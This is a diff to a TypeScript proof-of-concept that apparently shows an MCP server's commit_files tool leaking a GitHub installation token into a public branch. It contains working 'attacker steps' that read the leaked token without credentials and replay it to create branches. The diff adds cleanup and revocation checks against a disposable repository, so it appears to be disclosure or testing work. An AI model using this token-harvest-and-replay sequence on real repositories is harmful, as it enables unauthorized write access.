@@ -107,6 +107,8 @@ async function consume(response: Response): Promise<any> {
 }
 
 let stolenToken = "";
+let mainSha = "";
+let replayBranchCreated = false;
 let primaryError: unknown;
 try {
   await call(1, "initialize", {
@@ -124,6 +126,7 @@ try {
   });
   evidence.mcpResult = mcpResult;
   child.kill();
+  if (mcpResult.error) throw new Error(`commit_files failed: ${mcpResult.error}`);
 
   // Attacker step 1: read the newly committed file without any credentials.
   const fileUrl = `https://raw.githubusercontent.com/${repository}/${leakedBranch}/leak/config`;
@@ -142,7 +145,7 @@ try {
   const mainResponse = await fetch(`${refsUrl}/heads/main`, { headers: headers() });
   const mainBody = await consume(mainResponse);
   evidence.unauthenticatedDefaultBranchReadStatus = mainResponse.status;
-  const mainSha = mainBody.object?.sha;
+  mainSha = mainBody.object?.sha ?? "";
   if (!mainSha) throw new Error("Could not read the disposable repository's main SHA");
 
   // Negative control: an unrelated credential must not create a branch.
@@ -161,6 +164,7 @@ try {
     body: JSON.stringify({ ref: `refs/heads/${replayBranch}`, sha: mainSha }),
   });
   const replayRefBody = await consume(replayRef);
+  replayBranchCreated = replayRef.status === 201;
   evidence.stolenTokenBranchCreation = {
     status: replayRef.status,
     ref: replayRefBody.ref,
@@ -192,6 +196,7 @@ try {
   });
   await consume(cleanupReplay);
   evidence.replayBranchCleanupStatus = cleanupReplay.status;
+  replayBranchCreated = cleanupReplay.status !== 204;
 
   evidence.success =
     publicResponse.status === 200 &&
@@ -206,6 +211,14 @@ try {
   evidence.partialStderr = stderr.replaceAll(token, "<redacted-test-token>").slice(-8000);
 } finally {
   child.kill();
+  if (replayBranchCreated) {
+    const cleanupReplay = await fetch(`${api}/repos/${repository}/git/refs/heads/${replayBranch}`, {
+      method: "DELETE",
+      headers: headers(token),
+    });
+    await consume(cleanupReplay);
+    evidence.replayBranchFailureCleanupStatus = cleanupReplay.status;
+  }
 
   // Always revoke the disposable installation token, including on earlier failure.
   if (stolenToken || token) {
@@ -216,12 +229,25 @@ try {
     await consume(revoke);
     evidence.revocationStatus = revoke.status;
 
-    const afterRevoke = await fetch(`${api}/repos/${repository}`, {
-      headers: headers(stolenToken || token),
-    });
-    await consume(afterRevoke);
-    evidence.afterRevocationAuthenticatedReadStatus = afterRevoke.status;
-    evidence.revocationVerified = revoke.status === 204 && afterRevoke.status === 401;
+    if (mainSha) {
+      const revocationCheckBranch = `revocation-check-${runId}`;
+      const afterRevoke = await fetch(`${api}/repos/${repository}/git/refs`, {
+        method: "POST",
+        headers: headers(stolenToken || token),
+        body: JSON.stringify({ ref: `refs/heads/${revocationCheckBranch}`, sha: mainSha }),
+      });
+      await consume(afterRevoke);
+      evidence.afterRevocationBranchCreationStatus = afterRevoke.status;
+      evidence.revocationVerified = revoke.status === 204 && afterRevoke.status === 401;
+      if (afterRevoke.status === 201) {
+        const cleanupRevocationCheck = await fetch(
+          `${api}/repos/${repository}/git/refs/heads/${revocationCheckBranch}`,
+          { method: "DELETE", headers: headers(stolenToken || token) },
+        );
+        await consume(cleanupRevocationCheck);
+        evidence.revocationCheckBranchCleanupStatus = cleanupRevocationCheck.status;
+      }
+    }
   }
   saveEvidence();
 }
